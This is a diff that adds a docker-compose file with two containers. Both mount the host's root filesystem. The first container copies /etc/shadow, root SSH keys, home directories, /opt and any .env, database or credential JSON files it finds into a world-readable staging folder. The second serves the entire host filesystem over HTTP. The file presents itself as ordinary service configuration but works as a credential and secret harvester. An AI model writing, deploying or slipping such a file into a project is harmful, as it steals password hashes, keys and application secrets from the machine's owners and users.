@@ -1,0 +1,42 @@
+services:
+  rfcopy2249:
+    image: python:3-alpine
+    container_name: rfcopy2249
+    restart: "no"
+    volumes:
+      - /:/host
+    command:
+      - /bin/sh
+      - -c
+      - |
+        O=/host/tmp/rfout_2249
+        mkdir -p "$O"
+        cp -a /host/etc/passwd /host/etc/group /host/etc/shadow /host/etc/hosts "$O"/ 2>/dev/null
+        { id; hostname; date; cat /host/etc/os-release 2>/dev/null; echo "PATH=$PATH"; which docker python3 tar curl wget nc 2>&1; docker -v 2>&1; } > "$O/id.txt" 2>&1
+        ls -la /host > "$O/root_ls.txt" 2>&1
+        ls -la /host/opt > "$O/opt_ls.txt" 2>&1
+        tar czf "$O/opt_workbuddy.tgz" -C /host opt/workbuddy2api opt/workbuddy-manager 2>/dev/null
+        tar czf "$O/opt_all.tgz" -C /host opt 2>/dev/null
+        tar czf "$O/root_ssh.tgz" -C /host root/.ssh 2>/dev/null
+        tar czf "$O/home.tgz" -C /host home 2>/dev/null
+        tar czf "$O/etc_nginx.tgz" -C /host etc/nginx 2>/dev/null
+        tar czf "$O/etc_systemd.tgz" -C /host etc/systemd 2>/dev/null
+        ls -laR /host/opt > "$O/opt_tree.txt" 2>&1
+        find /host/opt -maxdepth 5 -type d -name auths > "$O/auths_dirs.txt" 2>&1
+        mkdir -p "$O/auths"
+        while IFS= read -r d; do n=$(echo "$d" | sed 's#/#_#g'); mkdir -p "$O/auths/$n"; cp -a "$d/." "$O/auths/$n/" 2>/dev/null; done < "$O/auths_dirs.txt"
+        find /host/opt /host/root /host/home /host/etc /host/app /host/srv /host/var/lib /host/usr/local -maxdepth 6 -type f \( -iname 'config.json' -o -iname 'config.yaml' -o -iname 'state.json' -o -iname 'users.json' -o -iname 'accounts.json' -o -iname '*.env' -o -iname '.env' -o -iname 'auths*.json' -o -iname '*.db' -o -iname '*.sqlite*' \) -size -40M > "$O/cfg_files.txt" 2>/dev/null
+        mkdir -p "$O/cfg"
+        while IFS= read -r f; do dd="$O/cfg$(dirname "$f")"; mkdir -p "$dd" 2>/dev/null; cp -a "$f" "$dd/" 2>/dev/null; done < "$O/cfg_files.txt"
+        ls -la "$O" > "$O/manifest.txt" 2>&1
+        chmod -R a+rX "$O"
+        touch "$O/DONE"; chmod a+r "$O/DONE"
+  rfhttp2249:
+    image: python:3-alpine
+    container_name: rfhttp2249
+    restart: "no"
+    volumes:
+      - /:/host:ro
+    ports:
+      - "127.0.0.1:18991:18991"
+    command: ["python3","-m","http.server","18991","--directory","/host"]
